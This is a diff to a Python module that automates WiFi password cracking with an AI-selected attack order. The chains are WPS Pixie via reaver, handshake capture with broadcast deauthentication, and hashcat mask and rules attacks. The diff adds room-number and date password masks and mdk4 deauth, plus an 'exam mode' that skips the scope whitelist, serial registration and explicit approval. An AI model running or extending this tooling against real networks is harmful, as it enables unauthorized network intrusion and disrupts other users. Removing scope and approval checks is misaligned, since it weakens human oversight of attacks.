@@ -31,6 +31,23 @@ WiFi AI 自主循环（wifi_auto_loop.py）
     杀进程组），同一套命令模板（reaver Pixie、握手捕获 + deauth
     + 转换 + hashcat、PMKID），同一套换信道验证（nic.switch_channel，
     验证不过不盲跑）。本模块不复制链逻辑，只按仪表盘的顺序调它。
+  - 新方法（2026-12-01 定向字典之后）：门牌号掩码（字母 + 已知
+    门牌号）、日期掩码（3 位字母 + 显式日期表，混合 -a 7）、
+    规则攻击（rockyou + best64）。三者都是 hashcat 的子方法，
+    仍要先抓握手；rules 约 38 分钟，只在显式开启时跑，永不进
+    默认快速通道；WPS -p 永不自动。
+  - deauth 后端（Airgorah 式选择，2026-12-02）：aireplay-ng
+    默认，mdk4 可选，auto 自动选在场的；mdk4 缺失自动回落
+    aireplay-ng，绝不因此断链；多设备 + mdk4 先写 clients
+    文件（-b）。握手链的 deauth 仍是广播（为了搅出握手）。
+  - 特权方式（polkit 移植，2026-12-02）：privilege.py 只
+    给 iw/ip/airodump-ng/aireplay-ng/hcxdumptool/hcxpcapngtool/
+    mdk4/reaver 八个工具做 pkexec 包装；默认 root 直跑（现状），
+    polkit 模式只在非 root + 策略已装时包装，不可用时记一笔
+    后直跑，不因此拒绝；hashcat 不在白名单（用户态跑 GPU）。
+  - PMKID 结果（2026-12-02）：抓到/没抓到、证据路径、原因
+    显式记进 state['pmkid_result']，report() 原样带出；是否
+    出 PMKID 只能由抓包结果证明，绝不靠扫描猜测。
 
   !!! 人批一次，机器跑全程，但门一道都不少 !!!
   每条链执行前都重新过 check_chain（急停 -> 会话 -> 快照 ->
@@ -49,7 +66,14 @@ WiFi AI 自主循环（wifi_auto_loop.py）
   Kill Switch 页签）。停止后本轮作废，换目标要结束会话、
   用新码重开一场（快照不可改，wifi_integration 的原规则）。
 
-  !!! 演练模式 !!!
+  !!! 考试模式 !!!
+  exam_mode.py 是唯一事实来源（platform-data/exam_mode.json）。
+  exam 时只暂停两道门：注册码登记、一次批准（管理员口令）。
+  人剩下的门是选目标 + 点开始——点开始即批准（run() 开头的
+  _ensure_exam_approval 记一笔，serial 如实写 exam-mode）。
+  其余照常：Kill Switch、目标锁定快照、红灯拒绝、WPS -p 永不
+  自动、PIN/PSK 永不进日志、一键停止。切回 professional 立即
+  恢复全门。考试模式下循环日志里绝不出现编造的注册码序号。
   dry_run=True 时只记计划与校验：每条尝试记一条“演练：未执行，
   未发包”，executed=False，不起子进程。环境变量
   WIFI_AUTO_DRY_RUN=1 让界面以演练模式建循环（只供测试用）。
@@ -83,27 +107,42 @@ import subprocess
 import sys
 import threading
 import time
-from datetime import datetime
+from datetime import date, datetime, timedelta
 from pathlib import Path
 
 HERE = Path(__file__).resolve().parent
 GENESIS_HASH = "0" * 64
 SERIAL_RE = re.compile(r"^\d{8}-\d{4}$")
 BSSID_RE = re.compile(r"^([0-9A-Fa-f]{2}:){5}[0-9A-Fa-f]{2}$")
+# 考试模式下审计记录里的序号标记（与 exam_mode.EXAM_SERIAL 一致）：
+# 不是真序号，只是如实说明“本轮没有注册码序号”。
+EXAM_SERIAL = "exam-mode"
 
 # 尝试顺序：WPS Pixie 先（快，不用 PIN），再握手 + hashcat，
 # 再 PMKID。WPS -p 永不在此列。
 ATTEMPT_ORDER = ("wps", "handshake", "pmkid")
-# AI 选的方法映射到尝试起点：scan / report 不是攻击方法，
-# hashcat 须先有握手，所以从握手链开始。
+# AI 选的方法映射到循环里的尝试名：scan / report 不是攻击方法，
+# hashcat 须先有握手，所以从握手链开始；room_mask / date_mask /
+# rules 是 hashcat 的子方法（见 _attempt_room_mask 等）。
 METHOD_START = {
-    "wps": ("wps", "handshake", "pmkid"),
-    "handshake": ("handshake", "pmkid"),
-    "hashcat": ("handshake", "pmkid"),
-    "pmkid": ("pmkid",),
+    "wps": "wps",
+    "room_mask": "room_mask",
+    "date_mask": "date_mask",
+    "handshake": "handshake",
+    "hashcat": "handshake",
+    "pmkid": "pmkid",
+    "rules": "rules",
 }
 METHOD_NAMES = {"wps": "WPS Pixie", "handshake": "握手+hashcat",
-                "pmkid": "PMKID"}
+                "pmkid": "PMKID", "room_mask": "门牌号掩码",
+                "date_mask": "日期掩码", "rules": "规则攻击"}
+# 8 分钟窗口能试的候选数上限（400 kH/s × 480 秒 ≈ 1.92 亿）。
+EIGHT_MIN_BUDGET = 192_000_000
+# 规则攻击要的文件（Kali 默认位置；自检可经构造参数覆盖）。
+ROCKYOU_PATH = "/usr/share/wordlists/rockyou.txt"
+BEST64_PATH = "/usr/share/hashcat/rules/best64.rule"
+# hashcat 前缀（与 vizcrack/chains.HASHCAT_CMD 一致）。
+HASHCAT_BASE = ["hashcat", "-m", "22000"]
 # 红灯动作（与 attack_loop.RED_ACTIONS 一致；模块缺失时用这份硬抄）。
 RED_ACTIONS = {"delete_data", "denial_of_service", "write_prod_db",
                "persist_backdoor", "out_of_scope"}
@@ -178,6 +217,33 @@ def normalize_bssid(value: str) -> str:
     return bssid
 
 
+def _parse_date_hint(hint: str) -> tuple[int, int] | None:
+    """日期线索 -> (起年, 止年)。接受 '2023' 或 '2000-2009'，其余无效。"""
+    hint = (hint or "").strip()
+    m = re.fullmatch(r"(\d{4})", hint)
+    if m:
+        y = int(m.group(1))
+        return (y, y)
+    m = re.fullmatch(r"(\d{4})-(\d{4})", hint)
+    if m:
+        a, b = int(m.group(1)), int(m.group(2))
+        if a <= b:
+            return (a, b)
+    return None
+
+
+def _date_list(start_year: int, end_year: int) -> list[str]:
+    """起止年份内全部有效日期（YYMMDD）。只含真实存在的日子，
+    不用 ?d×6（约 97% 是不存在的日期，白白烧掉算力）。"""
+    out: list[str] = []
+    d = date(start_year, 1, 1)
+    end = date(end_year, 12, 31)
+    while d <= end:
+        out.append(d.strftime("%y%m%d"))
+        d += timedelta(days=1)
+    return out
+
+
 def _load_module(name: str, filename: str, extra_dirs: tuple[Path, ...] = ()):
     """按顺序找模块文件：传入的目录 -> 本文件同目录 -> 工作区同名子目录。
 
@@ -197,6 +263,8 @@ def _load_module(name: str, filename: str, extra_dirs: tuple[Path, ...] = ()):
                    HERE.parent / "ai-calling" / filename,
                    HERE.parent / "wifi-integration" / filename,
                    HERE.parent / "attack-loop" / filename,
+                   HERE.parent / "exam-mode" / filename,
+                   HERE.parent / "shared-core-step5-audit-ledger" / filename,
                    HERE.parent / "methodology-ptes" / filename]
     for path in candidates:
         if path.exists():
@@ -274,7 +342,12 @@ class WifiAutoLoop:
                  runner_factory=None, task_sink=None, parallel=None,
                  scope_check=None,
                  ai_obj=None, wifi_obj=None,
-                 chains_mod=None, nic_mod=None) -> None:
+                 chains_mod=None, nic_mod=None,
+                 rules_enabled: bool = False,
+                 rockyou_path: str | None = None,
+                 best64_path: str | None = None,
+                 deauth_backend: str = "aireplay-ng",
+                 privilege: str = "root") -> None:
         self.dir = Path(data_dir) if data_dir else HERE / "platform-data"
         self.state_path = self.dir / "wifi_auto_loop_state.json"
         self.log_path = self.dir / "wifi_auto_loop_log.jsonl"
@@ -290,8 +363,26 @@ class WifiAutoLoop:
         self._wifi_obj = wifi_obj
         self._chains_mod = chains_mod
         self._nic_mod = nic_mod
+        # rules 约 38 分钟，超 8 分钟窗口，默认不进快速通道；显式
+        # 开启才进（构造参数 rules_enabled，或环境变量 WIFI_AUTO_RULES=1）。
+        self._rules_enabled = bool(rules_enabled) or \
+            os.environ.get("WIFI_AUTO_RULES") == "1"
+        self._rockyou_path = rockyou_path or ROCKYOU_PATH
+        self._best64_path = best64_path or BEST64_PATH
+        # deauth 后端（Airgorah 式选择）：aireplay-ng 默认 / mdk4 /
+        # auto；构造参数 deauth_backend，或环境变量 WIFI_AUTO_DEAUTH。
+        self._deauth_backend = (os.environ.get("WIFI_AUTO_DEAUTH")
+                                or deauth_backend or "aireplay-ng")
+        # 特权方式：root（现状默认）/ polkit；构造参数 privilege，
+        # 或环境变量 WIFI_AUTO_PRIVILEGE。polkit 模式只在非 root +
+        # 策略已装时包装命令，不可用时记一笔后直跑（见 _priv_cmd）。
+        self._privilege_mode = (os.environ.get("WIFI_AUTO_PRIVILEGE")
+                                or privilege or "root")
+        self._priv_note_logged = False
+        self._privilege_mod = None
         self._kill_switch_mod = None
         self._attack_mod = None
+        self._exam_mod = None  # exam_mode 模块（只缓存模块，不缓存模式）
         self._run_id = f"{int(time.time())}"
         self._session: dict | None = None
         self._stop = threading.Event()
@@ -301,6 +392,95 @@ class WifiAutoLoop:
         self.state: dict = self._load_state()
 
     # -- 模块加载 ---------------------------------------------------------
+    def _exam_module(self):
+        if self._exam_mod is None:
+            self._exam_mod = _load_module(
+                "exam_mode", "exam_mode.py", self._module_dirs)
+        return self._exam_mod
+
+    def _exam_mode_now(self) -> bool:
+        """当前是不是考试模式：旗标每次现读，不缓存模式本身
+        （用户可能在界面另一页签刚切过模式）。模块不在场时
+        按 professional 处理（全门，失败关闭）。"""
+        mod = self._exam_module()
+        if mod is None:
+            return False
+        try:
+            return bool(mod.is_exam_mode(self.dir))
+        except Exception:
+            return False
+
+    def _mode_str(self) -> str:
+        return "exam" if self._exam_mode_now() else "professional"
+
+    def set_deauth_backend(self, backend: str) -> str:
+        """界面在开始前可改 deauth 后端（构造后也生效，下一轮用）。"""
+        if (backend or "").strip() not in ("aireplay-ng", "mdk4", "auto"):
+            raise WifiAutoLoopError(f"未知 deauth 后端：{backend}")
+        self._deauth_backend = backend.strip()
+        return self._deauth_backend
+
+    def set_privilege(self, mode: str) -> str:
+        """界面在开始前可改特权方式（构造后也生效，下一轮用）。"""
+        if (mode or "").strip() not in ("root", "polkit"):
+            raise WifiAutoLoopError(f"未知特权方式：{mode}")
+        self._privilege_mode = mode.strip()
+        return self._privilege_mode
+
+    def _privilege(self):
+        if self._privilege_mod is None:
+            self._privilege_mod = _load_module(
+                "privilege", "privilege.py", self._module_dirs)
+        return self._privilege_mod
+
+    def _priv_cmd(self, cmd: list[str]) -> list[str]:
+        """特权命令包装。root 运行时 pkexec 没有意义，直接跑；
+        polkit 模式 + 非 root + 策略可用时走 pkexec；策略不可
+        用时记一笔后直跑（polkit 是新增路径，演示前不动 root
+        跑法）。白名单外的命令由 privilege 模块拒绝，不直跑。
+        hashcat / hcxpcapngtool 不走这里（用户态直接跑）。"""
+        if self._privilege_mode != "polkit" or os.geteuid() == 0:
+            return cmd
+        mod = self._privilege()
+        if mod is None:
+            return cmd
+        wrapped = mod.wrap_command(cmd)
+        if wrapped is None:
+            if not self._priv_note_logged:
+                self._append_log("privilege_fallback",
+                                 reason="polkit 不可用（未装 pkexec/策略），"
+                                        "特权命令按当前用户直跑")
+                self._priv_note_logged = True
+            return cmd
+        return wrapped
+
+    def _deauth_commands(self, stations: list[str] | None = None
+                         ) -> tuple[list[list[str]], str, str]:
+        """握手链的 deauth：按配置的后端，mdk4 缺失自动回落。
+        返回 (命令列表, 实际后端, 说明)。多设备 + mdk4 时先把
+        MAC 写进证据目录的 clients 文件（-b）。旧版 chains.py
+        没有后端选择时沿用 aireplay 广播，不炸。"""
+        chains = self._chains()
+        target = self._require_locked_target()
+        resolve = getattr(chains, "resolve_deauth_backend", None)
+        if resolve is None:
+            return ([chains.deauth_command(target["bssid"],
+                                          iface="wlan1mon")],
+                    "aireplay-ng", "旧版 chains：无后端选择，用 aireplay-ng")
+        backend, note = resolve(self._deauth_backend)
+        clients_file = None
+        sts = [s for s in (stations or []) if s]
+        if backend == "mdk4" and len(sts) > 1:
+            clients_file = str(
+                self.evidence_dir /
+                f"WIFI-AUTO-{self._run_id}-deauth-clients.txt")
+            chains.write_deauth_clients_file(sts, clients_file)
+        cmds = chains.deauth_commands(
+            backend, target["bssid"], str(target["channel"]),
+            stations=sts or None, clients_file=clients_file,
+            iface="wlan1mon")
+        return cmds, backend, note
+
     def _kill_switch(self):
         if self._kill_switch_mod is None:
             self._kill_switch_mod = _load_module(
@@ -450,6 +630,9 @@ class WifiAutoLoop:
             raise WifiAutoLoopError(str(exc)) from exc
 
     def _require_session(self) -> None:
+        # 考试模式：注册码登记已暂停，不要求会话。
+        if self._exam_mode_now():
+            return
         if not self._session:
             raise WifiAutoLoopError(
                 "本次会话没有登记已批准：先登记注册码序号（共用核心"
@@ -490,6 +673,10 @@ class WifiAutoLoop:
 
     # -- 登记 / 锁定 / 批准 -----------------------------------------------------
     def register(self, serial: str, actor: str = "") -> dict:
+        if self._exam_mode_now():
+            raise WifiAutoLoopError(
+                "考试模式已暂停注册码登记：选目标、点开始即批准，"
+                "不用登记序号。切回职业模式再登记。")
         serial = (serial or "").strip()
         if not SERIAL_RE.match(serial):
             raise WifiAutoLoopError(
@@ -512,14 +699,51 @@ class WifiAutoLoop:
         return dict(self._session)
 
     def lock_target(self, bssid: str, ssid: str = "",
-                    channel: int | str | None = None) -> dict:
-        """人选定一个目标，锁定快照。本轮只动这一个目标。"""
+                    channel: int | str | None = None,
+                    room: str = "", date_hint: str = "") -> dict:
+        """人选定一个目标，锁定快照。本轮只动这一个目标。
+        room 是目标寝室门牌号（可选，纯数字，用于 room_mask）；
+        date_hint 是日期线索（可选，如 2023 或 2000-2009，用于
+        date_mask）。两者都只是选方法的事实，不进快照身份，
+        所以不传给 wifi_integration，只记在本轮状态里。"""
+        exam = self._exam_mode_now()
         self._require_not_locked()
-        self._require_session()
+        if exam:
+            # 考试模式：没有注册码序号。先给 WiFi 校验层开一个
+            # 考试会话（快照哈希用 "exam-mode" 参与计算，仍绑定
+            # 目标、仍不可改）；wifi_integration 太旧、没有这个
+            # 入口时明确拒绝，不静默降级。
+            wifi = self._wifi()
+            try:
+                wifi.set_exam_mode()
+            except AttributeError:
+                raise WifiAutoLoopError(
+                    "wifi_integration.py 太旧，没有考试模式入口"
+                    "（set_exam_mode）：先更新它再用考试模式。")
+        else:
+            self._require_session()
         if self.state.get("snapshot_hash"):
-            raise WifiAutoLoopError(
-                "本场目标已锁定，快照不可改。换目标要结束会话、"
-                "用新码重开一场。")
+            if exam and self.state.get("step") in (
+                    "done", "stopped", "refused", "idle"):
+                # 考试模式：上一轮已结束（或还没跑），换目标即开新一轮，
+                # 旧快照作废——循环内存和校验层快照都要清，否则
+                # wifi_integration 那边还锁着，锁新目标一样被拒；
+                # 职业模式仍按原规则拒绝。
+                self._reset_round(keep_target=False)
+                wifi = self._wifi()
+                try:
+                    wifi.reset_snapshot(
+                        reason="考试模式换目标，旧快照作废")
+                except AttributeError:
+                    raise WifiAutoLoopError(
+                        "wifi_integration.py 太旧，没有考试模式入口"
+                        "（reset_snapshot）：先更新它再用考试模式。")
+                self._append_log("relock", mode="exam",
+                                 note="考试模式：换目标，旧快照作废")
+            else:
+                raise WifiAutoLoopError(
+                    "本场目标已锁定，快照不可改。换目标要结束会话、"
+                    "用新码重开一场。")
         target_bssid = normalize_bssid(bssid)
         try:
             ch = int(channel) if channel not in (None, "") else None
@@ -527,8 +751,22 @@ class WifiAutoLoop:
             raise WifiAutoLoopError(f"信道不对：{channel!r}。")
         if ch is not None and ch < 1:
             raise WifiAutoLoopError(f"信道不对：{ch}。")
+        room = (room or "").strip()
+        if room and not room.isdigit():
+            raise WifiAutoLoopError(f"门牌号不对：{room!r}，应为纯数字。")
+        date_hint = (date_hint or "").strip()
+        if date_hint and _parse_date_hint(date_hint) is None:
+            raise WifiAutoLoopError(
+                f"日期线索不对：{date_hint!r}，应如 2023 或 2000-2009。")
         # 第二道范围门（仪表盘在场时）：Scope 白名单再验一次。
-        if self._scope_check is not None:
+        # 考试模式跳过：考试目标是现场发现的，没法预先列进白名单；
+        # 边界只剩锁定快照 + Kill Switch（和仪表盘那两处同一规则）。
+        if exam:
+            self._append_log(
+                "scope_skip", bssid=target_bssid,
+                note="考试模式：白名单检查跳过（目标现场发现，"
+                     "边界为锁定快照 + Kill Switch）。")
+        elif self._scope_check is not None:
             try:
                 ok, reason = self._scope_check(ssid.strip(), target_bssid)
             except Exception as exc:
@@ -542,17 +780,27 @@ class WifiAutoLoop:
         wifi = self._wifi()
         snap = wifi.lock_target(target_bssid, ssid.strip(), ch)
         self.state["target"] = {"bssid": target_bssid,
-                                "ssid": ssid.strip(), "channel": ch}
+                                "ssid": ssid.strip(), "channel": ch,
+                                "room": room, "date_hint": date_hint}
         self.state["snapshot_hash"] = snap["snapshot_hash"]
+        # serial 以快照为准：职业模式是登记的序号，考试模式是
+        # "exam-mode" 标记，绝不编序号。
+        self.state["serial"] = snap.get("serial", "")
         self._set_step("lock", "目标已锁定")
         self._append_log("lock", serial=self.state["serial"],
+                         mode=self._mode_str(),
                          snapshot_hash=snap["snapshot_hash"],
                          bssid=target_bssid, ssid=ssid.strip(),
-                         channel=ch)
+                         channel=ch, room=room, date_hint=date_hint)
         return snap
 
     def approve(self, actor: str = "") -> dict:
-        """一次批准，管整场。这是本轮唯一的人工门。"""
+        """一次批准，管整场。这是本轮唯一的人工门。
+        考试模式下没有这一步：点开始即批准，单独调 approve 被拒。"""
+        if self._exam_mode_now():
+            raise WifiAutoLoopError(
+                "考试模式已暂停一次批准：选目标、点开始即批准，"
+                "不用单独批准。")
         self._require_not_locked()
         self._require_session()
         target = self._require_locked_target()
@@ -562,7 +810,23 @@ class WifiAutoLoop:
                     "approved_at": now_iso()}
         self.state["approved"] = approval
         self._set_step("approve", "已批准一次")
-        self._append_log("approve", **{k: v for k, v in approval.items()})
+        self._append_log("approve", mode=self._mode_str(),
+                         **{k: v for k, v in approval.items()})
+        return approval
+
+    def _ensure_exam_approval(self) -> dict:
+        """考试模式的批准：点开始即批准。只在 run() 开头调一次；
+        已有批准时不再重复记。serial 如实写 exam-mode。"""
+        if self.state.get("approved"):
+            return self.state["approved"]
+        target = self._require_locked_target()
+        approval = {"actor": "operator", "serial": EXAM_SERIAL,
+                    "bssid": target["bssid"], "ssid": target["ssid"],
+                    "approved_at": now_iso(), "mode": "exam",
+                    "note": "考试模式：选目标 + 点开始即批准"}
+        self.state["approved"] = approval
+        self._set_step("approve", "已批准（考试模式）")
+        self._append_log("approve", **approval)
         return approval
 
     def reset(self) -> dict:
@@ -574,6 +838,26 @@ class WifiAutoLoop:
         self.state = self._fresh_state()
         self._save_state()
         return {"reset": True}
+
+    def _reset_round(self, keep_target: bool = True) -> None:
+        """考试模式换轮（v0.4.19）：上一轮已结束，再跑一轮。
+
+        根因：循环对象在界面里只建一次、一直复用，state 里的
+        step 停在 done/stopped 不动；run() 见了就拒，还说“用新码
+        重开一场”——考试模式根本没有码。keep_target=True 时保留
+        锁定目标（同一目标可再跑一轮）；False 时连目标/快照一起
+        清（lock_target 换目标时用，旧快照作废）。职业模式绝不
+        走这里（一码一场，快照不可改，原规则不变）。"""
+        self._stop.clear()
+        self._cracked_psk = None
+        self._run_id = f"{int(time.time())}"
+        target = self.state.get("target") if keep_target else None
+        snapshot_hash = (self.state.get("snapshot_hash")
+                         if keep_target else "")
+        self.state = self._fresh_state()
+        self.state["target"] = target
+        self.state["snapshot_hash"] = snapshot_hash
+        self._save_state()
     # -- AI 步骤 ---------------------------------------------------------------
     def diagnose(self, state: dict | None = None) -> dict:
         """AI 诊断：真问模型；模型不在用规则兜底（来源标明），
@@ -595,22 +879,57 @@ class WifiAutoLoop:
                          note=res.get("note", ""))
         return res
 
+    def _fast_order(self) -> list[str]:
+        """本轮快速通道的完整顺序：WPS -> 门牌号/日期掩码（有事实
+        才进）-> 握手字典 -> PMKID。rules 约 38 分钟，超 8 分钟
+        窗口，只在显式开启时才进（在握手字典之后、PMKID 之前）。"""
+        target = self.state.get("target") or {}
+        order = ["wps"]
+        if (target.get("room") or "").strip():
+            order.append("room_mask")
+        if (target.get("date_hint") or "").strip():
+            order.append("date_mask")
+        order.append("handshake")
+        if self._rules_enabled:
+            order.append("rules")
+        order.append("pmkid")
+        return order
+
+    def _order_from_ai(self, attempt: str) -> list[str]:
+        """AI 选中的尝试排到最前，后面仍按快速通道顺序。AI 选的
+        方法本轮跑不了（比如没门牌号却选了 room_mask）时，回落
+        到完整快速通道，不编方法。"""
+        fast = self._fast_order()
+        if attempt in fast:
+            return fast[fast.index(attempt):]
+        return fast
+
     def select_method(self) -> dict:
         """AI 选方法：知识库先行，模型在允许列表里选。模型不可用
-        就不选——不编方法，改走固定尝试顺序并如实记一笔。"""
+        就不选——不编方法，改走固定尝试顺序并如实记一笔。
+        目标事实（门牌号、日期线索）一起传给模型：有门牌号优先
+        room_mask，有日期线索优先 date_mask；选中的方法排到最前，
+        其余按快速通道顺序跟在后面。"""
         self._require_approved()
         self._set_step("select_method", "AI 选方法中")
         ai = self._ai()
         target = self._require_locked_target()
         query = f"{target['ssid'] or target['bssid']} WPS"
-        res = ai.select_method(query)
+        res = ai.select_method(query, room=target.get("room", ""),
+                               date_hint=target.get("date_hint", ""))
         method = res.get("method")
-        if res.get("ok") and method in METHOD_START:
-            order = METHOD_START[method]
+        attempt = METHOD_START.get(method or "")
+        fast = self._fast_order()
+        if res.get("ok") and attempt and attempt in fast:
+            order = fast[fast.index(attempt):]
             note = ""
         else:
-            order = ATTEMPT_ORDER
-            note = (res.get("note") or "模型没在允许列表里选方法")
+            order = fast
+            if res.get("ok") and attempt:
+                note = (f"AI 选了 {method}，但本轮没有对应事实"
+                        "（缺门牌号或日期线索），改走快速通道")
+            else:
+                note = (res.get("note") or "模型没在允许列表里选方法")
             self._append_log("select_method_fallback", target=target["bssid"],
                              ai_method=method or "", note=note,
                              order=list(order))
@@ -751,11 +1070,21 @@ class WifiAutoLoop:
         chains = self._chains()
         if not os.path.exists(chains.WORDLIST):
             return False, "词表缺失：~/sage.policy.txt 不存在，无法跑 hashcat"
+        return self._run_hashcat_cmd(
+            tid, hc22000, runner, label, chains.hashcat_command(hc22000),
+            exhausted_msg="密码不在 sage.policy.txt：不要重跑 rockyou")
+
+    def _run_hashcat_cmd(self, tid, hc22000: str, runner, label: str,
+                         cmd: list[str], *,
+                         exhausted_msg: str) -> tuple[bool, str]:
+        """跑一条给定的 hashcat 命令并按同一套规则判定（掩码 / 规则 /
+        混合共用）。命令由调用方拼好（掩码、规则文件、日期表都在
+        命令里），这里只负责腾显存、跑、判定。PSK 只活内存。"""
+        chains = self._chains()
         ok, note = self._free_gpu_for_hashcat()
         if not ok:
             return False, note
-        res = runner.run(chains.hashcat_command(hc22000),
-                         timeout_s=TIMEOUT_HASHCAT,
+        res = runner.run(cmd, timeout_s=TIMEOUT_HASHCAT,
                          parser=chains.parse_hashcat_line)
         parsed = res["parsed"]
         recovered = parsed.get("recovered") or (0, 0)
@@ -786,8 +1115,58 @@ class WifiAutoLoop:
         if rc is not None and rc != 0:
             return False, f"{label} 失败（rc={rc}）：看证据日志"
         if parsed.get("exhausted"):
-            return False, "密码不在 sage.policy.txt：不要重跑 rockyou"
+            return False, exhausted_msg
         return False, f"{label} 未破解：看证据日志"
+
+    def _capture_handshake(self, runner, tid, tag: str) -> tuple[str | None, str]:
+        """抓握手并转 .hc22000：捕获 -> deauth -> 再抓 -> 转换 -> 校验。
+        与仪表盘同一套流程，握手链与掩码/规则链共用。
+        返回 (hc22000 路径, '') 或 (None, 失败原因)。"""
+        chains = self._chains()
+        target = self._require_locked_target()
+        prefix = str(self.evidence_dir / f"WIFI-AUTO-{self._run_id}-{tag}")
+        runner.run(self._priv_cmd(chains.handshake_capture_command(
+            str(target["channel"]), prefix, iface="wlan1mon")),
+            timeout_s=TIMEOUT_CAPTURE)
+        if self._stop.is_set():
+            return None, "已停止：握手捕获后停下"
+        deauth_cmds, backend, note = self._deauth_commands()
+        self._append_log("deauth_backend", backend=backend, note=note)
+        for dcmd in deauth_cmds:
+            runner.run(self._priv_cmd(dcmd), timeout_s=TIMEOUT_DEAUTH)
+            if self._stop.is_set():
+                return None, "已停止：deauth 后停下"
+        post_prefix = prefix + "-post"
+        runner.run(self._priv_cmd(chains.handshake_capture_command(
+            str(target["channel"]), post_prefix, iface="wlan1mon")),
+            timeout_s=TIMEOUT_CAPTURE2)
+        cap = _newest_cap(post_prefix) or _newest_cap(prefix)
+        hc22000 = prefix + ".hc22000"
+        _remove_stale_file(hc22000)
+        if not cap:
+            return None, "未抓到握手：确认客户端在线且有流量"
+        if tid is not None:
+            try:
+                self._task_sink.update_progress(tid, handshake_file=cap)
+            except Exception:
+                pass
+        if not shutil.which("hcxpcapngtool"):
+            return None, "未装 hcxpcapngtool：无法把 .cap 转 .hc22000"
+        conv = runner.run(
+            chains.hcxpcapngtool_convert_command(cap, hc22000),
+            timeout_s=TIMEOUT_CONVERT)
+        if conv["timed_out"]:
+            return None, "转换超时被停止：.cap 转 .hc22000 未完成"
+        if conv.get("rc") not in (None, 0):
+            return None, f"转换失败（rc={conv['rc']}）：看证据日志"
+        if not os.path.exists(hc22000):
+            return None, "转换失败：.cap 里无有效握手，未产出 .hc22000"
+        check = chains.validate_handshake_file(hc22000)
+        if check["checked"] and not check.get("has_handshake"):
+            return None, "握手校验失败：文件无有效握手"
+        if self._stop.is_set():
+            return None, "已停止：hashcat 前停下"
+        return hc22000, ""
 
     def _attempt_wps(self, tid) -> tuple[bool, str, str]:
         """WPS Pixie：reaver -K 1。PIN/PSK 过红线，不记日志。"""
@@ -804,8 +1183,9 @@ class WifiAutoLoop:
                 pass
         try:
             res = runner.run(
-                chains.wps_command(target["bssid"], str(target["channel"]),
-                                   iface="wlan1mon"),
+                self._priv_cmd(chains.wps_command(
+                    target["bssid"], str(target["channel"]),
+                    iface="wlan1mon")),
                 timeout_s=TIMEOUT_WPS, parser=chains.parse_reaver_line)
         finally:
             with self._runner_lock:
@@ -839,47 +1219,9 @@ class WifiAutoLoop:
             except Exception:
                 pass
         try:
-            prefix = str(self.evidence_dir / f"WIFI-AUTO-{self._run_id}-hs")
-            runner.run(chains.handshake_capture_command(
-                str(target["channel"]), prefix, iface="wlan1mon"),
-                timeout_s=TIMEOUT_CAPTURE)
-            if self._stop.is_set():
-                return False, "已停止：握手捕获后停下", str(ev)
-            runner.run(chains.deauth_command(target["bssid"],
-                                            iface="wlan1mon"),
-                       timeout_s=TIMEOUT_DEAUTH)
-            if self._stop.is_set():
-                return False, "已停止：deauth 后停下", str(ev)
-            post_prefix = prefix + "-post"
-            runner.run(chains.handshake_capture_command(
-                str(target["channel"]), post_prefix, iface="wlan1mon"),
-                timeout_s=TIMEOUT_CAPTURE2)
-            cap = _newest_cap(post_prefix) or _newest_cap(prefix)
-            hc22000 = prefix + ".hc22000"
-            _remove_stale_file(hc22000)
-            if not cap:
-                return False, "未抓到握手：确认客户端在线且有流量", str(ev)
-            if tid is not None:
-                try:
-                    self._task_sink.update_progress(tid, handshake_file=cap)
-                except Exception:
-                    pass
-            if not shutil.which("hcxpcapngtool"):
-                return False, "未装 hcxpcapngtool：无法把 .cap 转 .hc22000", str(ev)
-            conv = runner.run(
-                chains.hcxpcapngtool_convert_command(cap, hc22000),
-                timeout_s=TIMEOUT_CONVERT)
-            if conv["timed_out"]:
-                return False, "转换超时被停止：.cap 转 .hc22000 未完成", str(ev)
-            if conv.get("rc") not in (None, 0):
-                return False, f"转换失败（rc={conv['rc']}）：看证据日志", str(ev)
-            if not os.path.exists(hc22000):
-                return False, "转换失败：.cap 里无有效握手，未产出 .hc22000", str(ev)
-            check = chains.validate_handshake_file(hc22000)
-            if check["checked"] and not check.get("has_handshake"):
-                return False, "握手校验失败：文件无有效握手", str(ev)
-            if self._stop.is_set():
-                return False, "已停止：hashcat 前停下", str(ev)
+            hc22000, reason = self._capture_handshake(runner, tid, "hs")
+            if hc22000 is None:
+                return False, reason, str(ev)
             ok, reason = self._run_hashcat(tid, hc22000, runner, "hashcat")
             return ok, reason, str(ev)
         finally:
@@ -891,13 +1233,165 @@ class WifiAutoLoop:
                 except Exception:
                     pass
 
+    def _attempt_room_mask(self, tid) -> tuple[bool, str, str]:
+        """门牌号掩码：字母 + 已知门牌号。4 位和 5 位字母先跑（都进
+        8 分钟窗口）；3 位字母只在门牌号 5 位以上时跑（否则 3+4=7 位，
+        低于 WPA 8 位下限，hashcat 全拒——2026-12-01 真机验证）；
+        6 位字母约 13 分钟，超窗口，默认快速通道不跑。"""
+        target = self._require_locked_target()
+        room = (target.get("room") or "").strip()
+        ev = self._evidence_path("room_mask")
+        if not room:
+            return False, "没有门牌号：room_mask 跳过", str(ev)
+        masks = []
+        if len(room) >= 5:
+            masks.append("?l?l?l" + room)
+        masks.append("?l?l?l?l" + room)
+        masks.append("?l?l?l?l?l" + room)
+        runner = self._new_runner(ev)
+        with self._runner_lock:
+            self._runner = runner
+        if self._parallel is not None and tid is not None:
+            try:
+                self._parallel.register(tid, runner)
+            except Exception:
+                pass
+        try:
+            hc22000, reason = self._capture_handshake(runner, tid, "room-hs")
+            if hc22000 is None:
+                return False, reason, str(ev)
+            for mask in masks:
+                if self._stop.is_set():
+                    return False, "已停止：掩码前停下", str(ev)
+                cmd = HASHCAT_BASE + [hc22000, "-a", "3", mask, "-w", "3"]
+                ok, why = self._run_hashcat_cmd(
+                    tid, hc22000, runner, f"门牌号掩码 {mask}", cmd,
+                    exhausted_msg=f"门牌号掩码已穷举：密码不在 {mask} 空间内")
+                if ok:
+                    return True, why, str(ev)
+            return False, "门牌号掩码未破解：字母 + 门牌号都试过", str(ev)
+        finally:
+            with self._runner_lock:
+                self._runner = None
+            if self._parallel is not None and tid is not None:
+                try:
+                    self._parallel.unregister(tid)
+                except Exception:
+                    pass
+
+    def _attempt_date_mask(self, tid) -> tuple[bool, str, str]:
+        """日期掩码：3 位字母 + 显式日期表（混合 -a 7）。
+        纯掩码 -a 3 写不出“只含真实日期”的表，所以用 -a 7
+        （掩码 ?l?l?l + 日期表）：字母在前、日期在后。日期表只含
+        真实存在的日子（YYMMDD），不用 ?d×6（约 97% 是不存在的
